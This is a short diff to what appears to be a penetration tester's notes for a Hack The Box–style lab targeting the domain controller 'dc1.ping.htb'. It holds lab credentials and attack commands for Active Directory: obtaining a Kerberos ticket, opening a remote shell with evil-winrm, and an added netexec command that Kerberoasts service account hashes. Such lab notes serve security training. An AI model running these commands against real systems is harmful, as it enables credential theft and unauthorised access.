@@ -14,3 +14,6 @@ getTGT.py ping.htb/c.roberts:AssumedBreach123
 
 // check enum winrm
 KRB5CCNAME=c.roberts.ccache evil-winrm-py -i dc1.ping.htb -k
+
+// known what https://www.ibm.com/think/topics/kerberoasting
+nxc ldap dc1.ping.htb -u c.roberts -p AssumedBreach123 -k --kerberoast kerberoastLDAP
